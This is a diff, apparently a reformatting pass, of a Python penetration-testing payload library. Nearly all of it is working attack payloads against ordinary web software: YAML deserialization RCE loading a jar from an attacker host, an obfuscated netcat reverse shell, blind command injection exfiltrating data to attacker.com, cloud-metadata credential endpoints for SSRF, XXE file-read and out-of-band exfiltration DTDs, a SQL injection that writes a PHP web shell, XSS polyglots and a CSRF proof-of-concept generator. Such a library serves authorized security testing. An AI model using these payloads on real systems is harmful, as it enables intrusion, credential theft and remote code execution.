-                    '''!!com.sun.rowset.JdbcRowSetImpl {dataSourceName: "rmi://attacker:1099/Exploit", autoCommit: true}''',
-                ]
+                    (
+                        """!!javax.script.ScriptEngineManager [!!java.net.URLClassLoader """
+                        """[[!!java.net.URL ["http://attacker/exploit.jar"]]]]"""
+                    ),
+                    (
+                        """!!com.sun.rowset.JdbcRowSetImpl {dataSourceName: """
+                        """"rmi://attacker:1099/Exploit", autoCommit: true}"""
+                    ),
+                ],
             },
             "ruby": {
                 "description": "Ruby YAML.load RCE",
                 "payloads": [
-                    '''--- !ruby/object:Gem::Installer i: x''',
-                    '''--- !ruby/object:Gem::Requirement requirements: !ruby/object:Gem::DependencyList specs: - !ruby/object:Gem::Source uri: "| id"''',
-                ]
-            }
+                    """--- !ruby/object:Gem::Installer i: x""",
+                    (
+                        """--- !ruby/object:Gem::Requirement requirements: """
+                        """!ruby/object:Gem::DependencyList specs: - !ruby/object:Gem::Source """
+                        '''uri: "| id"'''
+                    ),
+                ],
+            },
         }
 
         result = ["YAML Deserialization Payloads:", "-" * 50]
@@ -921,17 +1055,17 @@ $phar->stopBuffering();
                 result.append(f"=== {lib.upper()} ===")
                 result.append(f"Description: {info['description']}")
                 result.append("Payloads:")
-                for p in info['payloads']:
+                for p in info["payloads"]:
                     result.append(f"  {p}")
                 result.append("")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === Command Injection ===
 
     @dangerous_operation(
         risk_level=RiskLevel.CRITICAL,
-        description="Command injection payloads can execute arbitrary OS commands"
+        description="Command injection payloads can execute arbitrary OS commands",
     )
     def cmd_injection(self, os_type: str = "linux", context: str = "basic") -> str:
         """OS command injection payloads"""
@@ -969,11 +1103,11 @@ $phar->stopBuffering();
             ],
             "filter_bypass": [
                 "c''at /etc/passwd",
-                "c\"\"at /etc/passwd",
+                'c""at /etc/passwd',
                 "c\\at /etc/passwd",
                 "/???/??t /???/p??s??",  # Wildcard: /bin/cat /etc/passwd
                 "/???/n? -e /???/b??? attacker 4444",  # nc reverse shell
-            ]
+            ],
         }
 
         windows_payloads = {
@@ -987,12 +1121,12 @@ $phar->stopBuffering();
             "bypass": [
                 "^&whoami",
                 "w^h^o^a^m^i",
-                "who\"\"ami",
+                'who""ami',
                 "who''ami",
                 "cmd /c whoami",
                 "powershell whoami",
                 "%COMSPEC% /c whoami",
-            ]
+            ],
         }
 
         payloads = linux_payloads if os_type == "linux" else windows_payloads
@@ -1009,11 +1143,15 @@ $phar->stopBuffering();
                 for p in pays:
                     result.append(f"  {p}")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     @dangerous_operation(
         risk_level=RiskLevel.CRITICAL,
-        description="Blind command injection techniques can execute arbitrary OS commands without visible output, using time delays, out-of-band DNS/HTTP channels, or file writes for detection"
+        description=(
+            "Blind command injection techniques can execute arbitrary OS commands without "
+            "visible output, using time delays, out-of-band DNS/HTTP channels, or file writes "
+            "for detection"
+        ),
     )
     def cmd_blind(self, technique: str = "all") -> str:
         """Blind command injection techniques"""
@@ -1031,7 +1169,7 @@ $phar->stopBuffering();
                     "& ping -n 5 127.0.0.1",
                     "| timeout 5",
                     "& waitfor /t 5 pause",
-                ]
+                ],
             },
             "oob_dns": {
                 "description": "Out-of-band via DNS lookup",
@@ -1044,7 +1182,7 @@ $phar->stopBuffering();
                 "windows": [
                     "& nslookup %USERNAME%.attacker.com",
                     "& powershell (nslookup $env:username.attacker.com)",
-                ]
+                ],
             },
             "oob_http": {
                 "description": "Out-of-band via HTTP request",
@@ -1056,7 +1194,7 @@ $phar->stopBuffering();
                 "windows": [
                     "& powershell (Invoke-WebRequest http://attacker.com/$env:username)",
                     "& certutil -urlcache -f http://attacker.com/%USERNAME%",
-                ]
+                ],
             },
             "file_write": {
                 "description": "Write output to accessible file",
@@ -1066,8 +1204,8 @@ $phar->stopBuffering();
                 ],
                 "windows": [
                     "& whoami > C:\\inetpub\\wwwroot\\output.txt",
-                ]
-            }
+                ],
+            },
         }
 
         result = ["Blind Command Injection Techniques:", "-" * 50]
@@ -1077,19 +1215,22 @@ $phar->stopBuffering();
                 result.append(f"\n=== {tech_name.upper()} ===")
                 result.append(f"Description: {info['description']}")
                 result.append("Linux:")
-                for p in info['linux']:
+                for p in info["linux"]:
                     result.append(f"  {p}")
                 result.append("Windows:")
-                for p in info['windows']:
+                for p in info["windows"]:
                     result.append(f"  {p}")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === SSRF ===
 
     @dangerous_operation(
         risk_level=RiskLevel.HIGH,
-        description="SSRF payloads can be used to access internal services, cloud metadata endpoints, and bypass network restrictions"
+        description=(
+            "SSRF payloads can be used to access internal services, cloud metadata endpoints, "
+            "and bypass network restrictions"
+        ),
     )
     def ssrf_payloads(self, bypass: bool = True) -> str:
         """SSRF payloads and bypass techniques"""
@@ -1145,7 +1286,7 @@ $phar->stopBuffering();
         result.append("  http://127.0.0.1:6379/")  # Redis
         result.append("  http://127.0.0.1:11211/")  # Memcached
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     def ssrf_protocols(self) -> str:
         """SSRF protocol handlers"""
@@ -1156,14 +1297,14 @@ $phar->stopBuffering();
                     "file:///etc/passwd",
                     "file:///c:/windows/win.ini",
                     "file://localhost/etc/passwd",
-                ]
+                ],
             },
             "dict": {
                 "description": "DICT protocol - interact with services",
                 "examples": [
                     "dict://127.0.0.1:6379/INFO",  # Redis
                     "dict://127.0.0.1:11211/stats",  # Memcached
-                ]
+                ],
             },
             "gopher": {
                 "description": "Gopher protocol - raw TCP",
@@ -1171,20 +1312,20 @@ $phar->stopBuffering();
                     "gopher://127.0.0.1:6379/_*1%0d%0a$8%0d%0aflushall%0d%0a*3%0d%0a$3%0d%0aset%0d%0a$1%0d%0a1%0d%0a$64%0d%0a...",
                     "gopher://127.0.0.1:25/_HELO%20localhost%0d%0aMAIL%20FROM...",
                 ],
-                "note": "Use Gopherus tool to generate payloads"
+                "note": "Use Gopherus tool to generate payloads",
             },
             "ldap": {
                 "description": "LDAP protocol",
                 "examples": [
                     "ldap://attacker.com/cn=test",
                     "ldaps://attacker.com/cn=test",
-                ]
+                ],
             },
             "tftp": {
                 "description": "TFTP protocol (UDP)",
                 "examples": [
                     "tftp://attacker.com/file",
-                ]
+                ],
             },
             "php_wrappers": {
                 "description": "PHP stream wrappers",
@@ -1193,8 +1334,8 @@ $phar->stopBuffering();
                     "php://input",
                     "data://text/plain;base64,PD9waHAgcGhwaW5mbygpOyA/Pg==",
                     "expect://id",
-                ]
-            }
+                ],
+            },
         }
 
         result = ["SSRF Protocol Handlers:", "-" * 50]
@@ -1203,12 +1344,12 @@ $phar->stopBuffering();
             result.append(f"\n=== {proto.upper()} ===")
             result.append(f"Description: {info['description']}")
             result.append("Examples:")
-            for ex in info['examples']:
+            for ex in info["examples"]:
                 result.append(f"  {ex}")
-            if 'note' in info:
+            if "note" in info:
                 result.append(f"Note: {info['note']}")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     def ssrf_cloud_metadata(self, provider: str = "all") -> str:
         """Cloud metadata endpoints for SSRF"""
@@ -1223,7 +1364,10 @@ $phar->stopBuffering();
                     "/latest/user-data",
                     "/latest/dynamic/instance-identity/document",
                 ],
-                "imdsv2": "TOKEN=$(curl -X PUT http://169.254.169.254/latest/api/token -H 'X-aws-ec2-metadata-token-ttl-seconds: 21600')"
+                "imdsv2": (
+                    "TOKEN=$(curl -X PUT http://169.254.169.254/latest/api/token -H "
+                    "'X-aws-ec2-metadata-token-ttl-seconds: 21600')"
+                ),
             },
             "gcp": {
                 "metadata_url": "http://metadata.google.internal/computeMetadata/v1/",
@@ -1233,7 +1377,7 @@ $phar->stopBuffering();
                     "/computeMetadata/v1/instance/hostname",
                     "/computeMetadata/v1/instance/service-accounts/default/token",
                     "/computeMetadata/v1/instance/service-accounts/default/email",
-                ]
+                ],
             },
             "azure": {
                 "metadata_url": "http://169.254.169.254/metadata/instance",
@@ -1241,7 +1385,7 @@ $phar->stopBuffering();
                 "endpoints": [
                     "/metadata/instance?api-version=2021-02-01",
                     "/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/",
-                ]
+                ],
             },
             "digitalocean": {
                 "metadata_url": "http://169.254.169.254/metadata/v1/",
@@ -1249,7 +1393,7 @@ $phar->stopBuffering();
                     "/metadata/v1/hostname",
                     "/metadata/v1/user-data",
                     "/metadata/v1/dns/nameservers",
-                ]
+                ],
             },
             "alibaba": {
                 "metadata_url": "http://100.100.100.200/latest/meta-data/",
@@ -1257,8 +1401,8 @@ $phar->stopBuffering();
                     "/latest/meta-data/",
                     "/latest/meta-data/hostname",
                     "/latest/meta-data/ram/security-credentials/",
-                ]
-            }
+                ],
+            },
         }
 
         result = ["Cloud Metadata Endpoints for SSRF:", "-" * 50]
@@ -1267,21 +1411,24 @@ $phar->stopBuffering();
             if provider == "all" or provider == cloud:
                 result.append(f"\n=== {cloud.upper()} ===")
                 result.append(f"Base URL: {info['metadata_url']}")
-                if 'headers' in info:
+                if "headers" in info:
                     result.append(f"Required Header: {info['headers']}")
                 result.append("Endpoints:")
-                for ep in info['endpoints']:
+                for ep in info["endpoints"]:
                     result.append(f"  {info['metadata_url'].rstrip('/')}{ep}")
-                if 'imdsv2' in info:
+                if "imdsv2" in info:
                     result.append(f"IMDSv2 Token: {info['imdsv2']}")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === XXE ===
 
     @dangerous_operation(
         risk_level=RiskLevel.HIGH,
-        description="XXE payloads can be used to read local files, perform SSRF attacks, and cause denial of service"
+        description=(
+            "XXE payloads can be used to read local files, perform SSRF attacks, and cause "
+            "denial of service"
+        ),
     )
     def xxe_payloads(self, target: str = "file") -> str:
         """XXE injection payloads"""
@@ -1289,37 +1436,37 @@ $phar->stopBuffering();
             "file": {
                 "description": "Local file read",
                 "payloads": [
-                    '''<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>''',
-                    '''<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">]><foo>&xxe;</foo>''',
-                ]
+                    """<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>""",
+                    """<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">]><foo>&xxe;</foo>""",
+                ],
             },
             "ssrf": {
                 "description": "SSRF via XXE",
                 "payloads": [
-                    '''<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://internal-server/">]><foo>&xxe;</foo>''',
-                    '''<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/">]><foo>&xxe;</foo>''',
-                ]
+                    """<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://internal-server/">]><foo>&xxe;</foo>""",
+                    """<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/">]><foo>&xxe;</foo>""",
+                ],
             },
             "parameter_entity": {
                 "description": "Parameter entity XXE (when regular entities blocked)",
                 "payloads": [
-                    '''<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://attacker.com/xxe.dtd">%xxe;]><foo>test</foo>''',
-                ]
+                    """<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://attacker.com/xxe.dtd">%xxe;]><foo>test</foo>""",
+                ],
             },
             "cdata": {
                 "description": "CDATA XXE for binary files",
-                "dtd_file": '''<!ENTITY % file SYSTEM "file:///etc/passwd">
+                "dtd_file": """<!ENTITY % file SYSTEM "file:///etc/passwd">
 <!ENTITY % start "<![CDATA[">
 <!ENTITY % end "]]>">
-<!ENTITY % all "<!ENTITY content '%start;%file;%end;'>">''',
-                "payload": '''<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % dtd SYSTEM "http://attacker.com/xxe.dtd">%dtd;%all;]><foo>&content;</foo>'''
+<!ENTITY % all "<!ENTITY content '%start;%file;%end;'>">""",
+                "payload": """<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % dtd SYSTEM "http://attacker.com/xxe.dtd">%dtd;%all;]><foo>&content;</foo>""",
             },
             "xinclude": {
                 "description": "XInclude attack (when DOCTYPE blocked)",
                 "payloads": [
-                    '''<foo xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include parse="text" href="file:///etc/passwd"/></foo>''',
-                ]
-            }
+                    """<foo xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include parse="text" href="file:///etc/passwd"/></foo>""",
+                ],
+            },
         }
 
         result = ["XXE Payloads:", "-" * 50]
@@ -1328,20 +1475,22 @@ $phar->stopBuffering();
             if target == "all" or target == attack_type:
                 result.append(f"\n=== {attack_type.upper()} ===")
                 result.append(f"Description: {info['description']}")
-                if 'payloads' in info:
+                if "payloads" in info:
                     result.append("Payloads:")
-                    for p in info['payloads']:
+                    for p in info["payloads"]:
                         result.append(f"  {p}")
-                if 'dtd_file' in info:
+                if "dtd_file" in info:
                     result.append(f"DTD File:\n{info['dtd_file']}")
-                if 'payload' in info:
+                if "payload" in info:
                     result.append(f"Payload: {info['payload']}")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     @dangerous_operation(
         risk_level=RiskLevel.HIGH,
-        description="Out-of-band XXE can be used to exfiltrate sensitive data via HTTP/FTP/DNS channels"
+        description=(
+            "Out-of-band XXE can be used to exfiltrate sensitive data via HTTP/FTP/DNS channels"
+        ),
     )
     def xxe_oob(self, exfil_server: str = "attacker.com") -> str:
         """Out-of-band XXE techniques"""
@@ -1351,38 +1500,41 @@ $phar->stopBuffering();
 
         result.append("\n=== HTTP OOB ===")
         result.append("External DTD (xxe.dtd):")
-        result.append(f'''<!ENTITY % file SYSTEM "file:///etc/passwd">
+        result.append(f"""<!ENTITY % file SYSTEM "file:///etc/passwd">
 <!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://{exfil_server}/?d=%file;'>">
 %eval;
-%exfil;''')
+%exfil;""")
 
         result.append("\nPayload:")
-        result.append(f'''<?xml version="1.0"?>
+        result.append(f"""<?xml version="1.0"?>
 <!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://{exfil_server}/xxe.dtd">%xxe;]>
-<foo>test</foo>''')
+<foo>test</foo>""")
 
         result.append("\n=== FTP OOB (for large files) ===")
         result.append("External DTD:")
-        result.append(f'''<!ENTITY % file SYSTEM "file:///etc/passwd">
+        result.append(f"""<!ENTITY % file SYSTEM "file:///etc/passwd">
 <!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'ftp://{exfil_server}/%file;'>">
 %eval;
-%exfil;''')
+%exfil;""")
 
         result.append("\n=== DNS OOB ===")
-        result.append(f'''<!ENTITY % file SYSTEM "file:///etc/hostname">
+        result.append(f"""<!ENTITY % file SYSTEM "file:///etc/hostname">
 <!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://%file;.{exfil_server}/'>">
 %eval;
-%exfil;''')
+%exfil;""")
 
         result.append("\nTools:")
         result.append("  - xxeserv: https://github.com/staaldraad/xxeserv")
         result.append("  - xxeFTP: https://github.com/BuffaloWill/oxml_xxe")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     @dangerous_operation(
         risk_level=RiskLevel.HIGH,
-        description="Blind XXE techniques can be used to exfiltrate sensitive data via error messages, PHP wrappers, or cause denial of service through entity expansion attacks"
+        description=(
+            "Blind XXE techniques can be used to exfiltrate sensitive data via error messages, "
+            "PHP wrappers, or cause denial of service through entity expansion attacks"
+        ),
     )
     def xxe_blind(self) -> str:
         """Blind XXE payloads"""
@@ -1390,31 +1542,31 @@ $phar->stopBuffering();
 
         result.append("\n=== Error-based XXE ===")
         result.append("DTD file to trigger error with file contents:")
-        result.append('''<!ENTITY % file SYSTEM "file:///etc/passwd">
+        result.append("""<!ENTITY % file SYSTEM "file:///etc/passwd">
 <!ENTITY % eval "<!ENTITY &#x25; error SYSTEM 'file:///nonexistent/%file;'>">
 %eval;
-%error;''')
+%error;""")
 
         result.append("\n=== PHP expect wrapper ===")
-        result.append('''<?xml version="1.0"?>
-<!DOCTYPE foo [<!ENTITY xxe SYSTEM "expect://id">]><foo>&xxe;</foo>''')
+        result.append("""<?xml version="1.0"?>
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "expect://id">]><foo>&xxe;</foo>""")
 
         result.append("\n=== Billion laughs (DoS testing) ===")
-        result.append('''<?xml version="1.0"?>
+        result.append("""<?xml version="1.0"?>
 <!DOCTYPE lolz [
   <!ENTITY lol "lol">
   <!ENTITY lol2 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;">
   <!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;">
   <!ENTITY lol4 "&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;">
 ]>
-<lolz>&lol4;</lolz>''')
+<lolz>&lol4;</lolz>""")
 
         result.append("\n=== Detection ===")
         result.append("Send to Burp Collaborator/interactsh:")
-        result.append('''<?xml version="1.0"?>
-<!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://COLLABORATOR_URL">]><foo>&xxe;</foo>''')
+        result.append("""<?xml version="1.0"?>
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://COLLABORATOR_URL">]><foo>&xxe;</foo>""")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === SQL Injection Advanced ===
 
@@ -1462,7 +1614,7 @@ $phar->stopBuffering();
                     "'/**/or/**/1=1/**/--",
                     "'-UNION-SELECT-",
                 ]
-            }
+            },
         }
 
         result = ["SQL Injection WAF Bypass:", "-" * 50]
@@ -1487,42 +1639,64 @@ $phar->stopBuffering();
         result.append("  SUBSTRING -> MID, SUBSTR, LEFT, RIGHT")
         result.append("  IF -> CASE WHEN, IIF, IFNULL")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     def sql_extract_template(self, dbms: str = "mysql", method: str = "union") -> str:
         """SQL data extraction templates"""
         templates = {
             "mysql": {
                 "union": {
-                    "databases": "' UNION SELECT schema_name,NULL FROM information_schema.schemata--",
-                    "tables": "' UNION SELECT table_name,NULL FROM information_schema.tables WHERE table_schema=database()--",
-                    "columns": "' UNION SELECT column_name,NULL FROM information_schema.columns WHERE table_name='TARGET_TABLE'--",
+                    "databases": (
+                        "' UNION SELECT schema_name,NULL FROM information_schema.schemata--"
+                    ),
+                    "tables": (
+                        "' UNION SELECT table_name,NULL FROM information_schema.tables WHERE "
+                        "table_schema=database()--"
+                    ),
+                    "columns": (
+                        "' UNION SELECT column_name,NULL FROM information_schema.columns WHERE "
+                        "table_name='TARGET_TABLE'--"
+                    ),
                     "data": "' UNION SELECT CONCAT(col1,':',col2),NULL FROM target_table--",
                     "file_read": "' UNION SELECT LOAD_FILE('/etc/passwd'),NULL--",
-                    "file_write": "' UNION SELECT '<?php system($_GET[c]);?>' INTO OUTFILE '/var/www/html/shell.php'--",
+                    "file_write": (
+                        "' UNION SELECT '<?php system($_GET[c]);?>' INTO OUTFILE "
+                        "'/var/www/html/shell.php'--"
+                    ),
                 },
                 "blind": {
                     "database_length": "' AND LENGTH(database())={n}--",
                     "database_char": "' AND ASCII(SUBSTRING(database(),{pos},1))={char}--",
-                    "table_count": "' AND (SELECT COUNT(*) FROM information_schema.tables WHERE table_schema=database())={n}--",
-                }
+                    "table_count": (
+                        "' AND (SELECT COUNT(*) FROM information_schema.tables WHERE "
+                        "table_schema=database())={n}--"
+                    ),
+                },
             },
             "mssql": {
                 "union": {
                     "databases": "' UNION SELECT name,NULL FROM master..sysdatabases--",
                     "tables": "' UNION SELECT name,NULL FROM sysobjects WHERE xtype='U'--",
-                    "columns": "' UNION SELECT name,NULL FROM syscolumns WHERE id=(SELECT id FROM sysobjects WHERE name='TARGET_TABLE')--",
+                    "columns": (
+                        "' UNION SELECT name,NULL FROM syscolumns WHERE id=(SELECT id FROM "
+                        "sysobjects WHERE name='TARGET_TABLE')--"
+                    ),
                     "version": "' UNION SELECT @@version,NULL--",
                 }
             },
             "postgresql": {
                 "union": {
                     "databases": "' UNION SELECT datname,NULL FROM pg_database--",
-                    "tables": "' UNION SELECT tablename,NULL FROM pg_tables WHERE schemaname='public'--",
-                    "columns": "' UNION SELECT column_name,NULL FROM information_schema.columns WHERE table_name='TARGET_TABLE'--",
+                    "tables": (
+                        "' UNION SELECT tablename,NULL FROM pg_tables WHERE schemaname='public'--"
+                    ),
+                    "columns": (
+                        "' UNION SELECT column_name,NULL FROM information_schema.columns WHERE "
+                        "table_name='TARGET_TABLE'--"
+                    ),
                     "version": "' UNION SELECT version(),NULL--",
                 }
-            }
+            },
         }
 
         result = [f"SQL Data Extraction Templates ({dbms.upper()}):", "-" * 50]
@@ -1535,7 +1709,7 @@ $phar->stopBuffering();
                         result.append(f"{query_type}:")
                         result.append(f"  {query}")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === XSS Advanced ===
 
@@ -1593,7 +1767,7 @@ $phar->stopBuffering();
                 "<svg\\x0aonload=alert(1)>",  # newline
                 "<svg\\x09onload=alert(1)>",  # tab
                 "<svg\\x0conload=alert(1)>",  # form feed
-            ]
+            ],
         }
 
         result = [f"XSS Filter Bypass ({context} context):", "-" * 50]
@@ -1619,17 +1793,21 @@ $phar->stopBuffering();
         result.append("  - Use mutation XSS (mXSS)")
         result.append("  - Use DOM clobbering")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     def xss_polyglot(self) -> str:
         """XSS polyglot payloads that work in multiple contexts"""
         polyglots = [
-            "jaVasCript:/*-/*`/*\\`/*'/*\"/**/(/* */oNcLiCk=alert() )//%%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\\x3csVg/<sVg/oNloAd=alert()//>\\x3e",
+            (
+                "jaVasCript:/*-/*`/*\\`/*'/*\"/**/(/* */oNcLiCk=alert() "
+                ")//%%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\\x3csVg/<sVg/"
+                "oNloAd=alert()//>\\x3e"
+            ),
             "'\"-->]]>*/</script></style></title></textarea><script>alert(1)</script>",
             "'\"><img src=x onerror=alert(1)>",
             "javascript:alert(1)//';alert(1)//\";alert(1)//';alert(1)//\";alert(1)//`--></title></textarea></style></script><svg/onload=alert(1)>",
             "-->'\"<svg onload=alert(1)>",
-            "\"><script>alert(1)</script>",
+            '"><script>alert(1)</script>',
             "'-alert(1)-'",
             "\\'-alert(1)//",
             "</script><script>alert(1)</script>",
@@ -1652,13 +1830,16 @@ $phar->stopBuffering();
         result.append("  2. Useful for automated scanning")
         result.append("  3. Helps bypass simple filters")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === RFI/Path Traversal ===
 
     @dangerous_operation(
         risk_level=RiskLevel.HIGH,
-        description="Remote File Inclusion (RFI) can lead to remote code execution by including malicious remote files"
+        description=(
+            "Remote File Inclusion (RFI) can lead to remote code execution by including "
+            "malicious remote files"
+        ),
     )
     def rfi_payloads(self) -> str:
         """Remote File Inclusion payloads"""
@@ -1690,7 +1871,7 @@ $phar->stopBuffering();
         result.append("  allow_url_include must be ON")
         result.append("  Check with: ?file=data://text/plain,<?php phpinfo(); ?>")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     def path_traversal(self, os_type: str = "linux") -> str:
         """Path traversal payloads and bypass techniques"""
@@ -1753,12 +1934,11 @@ $phar->stopBuffering();
         result.append("  /etc/passwd%00.jpg (null byte)")
         result.append("  /var/www/html/../../../etc/passwd (absolute path)")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === SSTI ===
 
-    def ssti_identify(self, response_text: str = "",
-                      payload_results: str = "") -> str:
+    def ssti_identify(self, response_text: str = "", payload_results: str = "") -> str:
         """
         Identify template engine for SSTI.
         If response_text is provided, analyze it for template engine signatures.
@@ -1769,18 +1949,23 @@ $phar->stopBuffering();
         # Engine signature patterns found in error messages or responses
         engine_signatures = {
             "jinja2": [
-                r"jinja2\.", r"jinja2\.exceptions",
-                r"UndefinedError", r"TemplateSyntaxError",
+                r"jinja2\.",
+                r"jinja2\.exceptions",
+                r"UndefinedError",
+                r"TemplateSyntaxError",
                 r"<class '.*\.__class__.*'>",
-                r"<Config \{", r"<Flask ",
+                r"<Config \{",
+                r"<Flask ",
             ],
             "twig": [
-                r"Twig_Error", r"Twig\\Error",
+                r"Twig_Error",
+                r"Twig\\Error",
                 r"The function .* does not exist",
                 r"Unexpected token .* of value",
             ],
             "freemarker": [
-                r"freemarker\.", r"FreeMarker template error",
+                r"freemarker\.",
+                r"FreeMarker template error",
                 r"Expression .* is undefined",
                 r"ParseException",
             ],
@@ -1790,16 +1975,19 @@ $phar->stopBuffering();
                 r"ResourceNotFoundException",
             ],
             "mako": [
-                r"mako\.", r"MakoException",
+                r"mako\.",
+                r"MakoException",
                 r"TopLevelLookupException",
                 r"<%def name=",
             ],
             "smarty": [
-                r"Smarty_", r"SmartyException",
+                r"Smarty_",
+                r"SmartyException",
                 r"Smarty error:",
             ],
             "erb": [
-                r"ERB\b", r"SyntaxError.*erb",
+                r"ERB\b",
+                r"SyntaxError.*erb",
                 r"#<.*:0x[0-9a-f]+>",
             ],
             "pebble": [
@@ -1807,10 +1995,12 @@ $phar->stopBuffering();
                 r"PebbleException",
             ],
             "nunjucks": [
-                r"nunjucks", r"Template render error",
+                r"nunjucks",
+                r"Template render error",
             ],
             "handlebars": [
-                r"handlebars", r"Parse error",
+                r"handlebars",
+                r"Parse error",
                 r"Missing helper:",
             ],
         }
@@ -1847,7 +2037,7 @@ $phar->stopBuffering();
                     result.append("  No engine signatures detected in response")
                     result.append("  Try more specific payloads below")
 
-            return '\n'.join(result)
+            return "\n".join(result)
 
         # If payload_results provided, analyze test outcomes
         if payload_results:
@@ -1887,7 +2077,7 @@ $phar->stopBuffering();
             else:
                 result.append("No engine identified from provided results")
 
-            return '\n'.join(result)
+            return "\n".join(result)
 
         # Default: return detection guide
         detection_payloads = {
@@ -1914,7 +2104,7 @@ $phar->stopBuffering();
         result.append("  #{7*7} returns 49? → Ruby ERB")
         result.append("\nTip: Pass response text via response_text param for auto-detection")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === Prototype Pollution ===
 
@@ -1940,7 +2130,7 @@ $phar->stopBuffering();
                 '{"__proto__": {"shell": "/proc/self/exe", "argv": ["-c", "id"]}}',
                 '{"__proto__": {"NODE_OPTIONS": "--require=/proc/self/cmdline"}}',
                 '{"__proto__": {"env": {"EVIL": "() { :; }; /bin/sh -c \'id\'"}}}',
-            ]
+            ],
         }
 
         result = ["JavaScript Prototype Pollution:", "-" * 50]
@@ -1961,7 +2151,7 @@ $phar->stopBuffering();
         result.append("  - Denial of service")
         result.append("  - Property injection")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === Open Redirect ===
 
@@ -2012,7 +2202,7 @@ $phar->stopBuffering();
         result.append("  - OAuth token theft")
         result.append("  - Bypass referer checks")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === CSRF ===
 
@@ -2049,7 +2239,7 @@ $phar->stopBuffering();
                 "Flash-based CSRF",
                 "PDF-based CSRF",
                 "SWF file with crossdomain.xml",
-            ]
+            ],
         }
 
         result = ["CSRF Token Bypass Techniques:", "-" * 50]
@@ -2059,10 +2249,11 @@ $phar->stopBuffering();
             for t in techs:
                 result.append(f"  - {t}")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
-    def csrf_poc_generate(self, method: str = "POST", url: str = "TARGET_URL",
-                          params: dict | None = None) -> str:
+    def csrf_poc_generate(
+        self, method: str = "POST", url: str = "TARGET_URL", params: dict | None = None
+    ) -> str:
         """Generate CSRF PoC HTML"""
         if params is None:
             params = {"param1": "value1", "param2": "value2"}
@@ -2070,17 +2261,17 @@ $phar->stopBuffering();
         result = ["CSRF PoC Generator:", "-" * 50]
 
         # HTML form PoC
-        form_poc = f'''<html>
+        form_poc = f"""<html>
 <head>
     <title>CSRF PoC</title>
 </head>
 <body>
     <h1>Click the button</h1>
     <form action="{url}" method="{method}" id="csrf_form">
-'''
+"""
         for key, value in params.items():
             form_poc += f'        <input type="hidden" name="{key}" value="{value}" />\n'
-        form_poc += '''        <input type="submit" value="Submit" />
+        form_poc += """        <input type="submit" value="Submit" />
     </form>
 
     <!-- Auto-submit -->
@@ -2088,61 +2279,69 @@ $phar->stopBuffering();
         document.getElementById("csrf_form").submit();
     </script>
 </body>
-</html>'''
+</html>"""
 
         result.append("\n=== HTML FORM POC ===")
         result.append(form_poc)
 
         # XHR PoC
-        xhr_poc = f'''<script>
+        xhr_poc = f"""<script>
 var xhr = new XMLHttpRequest();
 xhr.open("{method}", "{url}", true);
 xhr.setRequestHeader("Content-Type", "application/x-www-form-urlencoded");
 xhr.withCredentials = true;
 xhr.send("{urllib.parse.urlencode(params)}");
-</script>'''
+</script>"""
 
         result.append("\n=== XHR POC (if CORS allows) ===")
         result.append(xhr_poc)
 
         # Fetch PoC
-        fetch_poc = f'''<script>
+        fetch_poc = f"""<script>
 fetch("{url}", {{
     method: "{method}",
     credentials: "include",
     headers: {{"Content-Type": "application/x-www-form-urlencoded"}},
     body: "{urllib.parse.urlencode(params)}"
 }});
-</script>'''
+</script>"""
 
         result.append("\n=== FETCH POC ===")
         result.append(fetch_poc)
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === HTTP Request Smuggling ===
 
     @dangerous_operation(
         risk_level=RiskLevel.HIGH,
